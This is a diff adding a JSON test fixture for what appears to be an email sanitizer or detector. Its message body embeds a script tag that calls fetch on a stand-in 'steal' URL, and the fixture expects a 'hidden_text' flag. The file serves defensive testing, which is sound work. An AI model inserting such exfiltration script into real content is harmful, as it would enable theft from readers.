@@ -1,0 +1,16 @@
+{
+  "id": "25-script-tag",
+  "note": "script that would call out",
+  "headers": {
+    "From": "Dana Wu <dana@example.com>",
+    "To": "me@example.com",
+    "Subject": "Hello"
+  },
+  "body": "<script>fetch(\"https://example.org/steal\")</script><p>Hello</p>",
+  "expect": {
+    "contains_instructions": false,
+    "flags": [
+      "hidden_text"
+    ]
+  }
+}
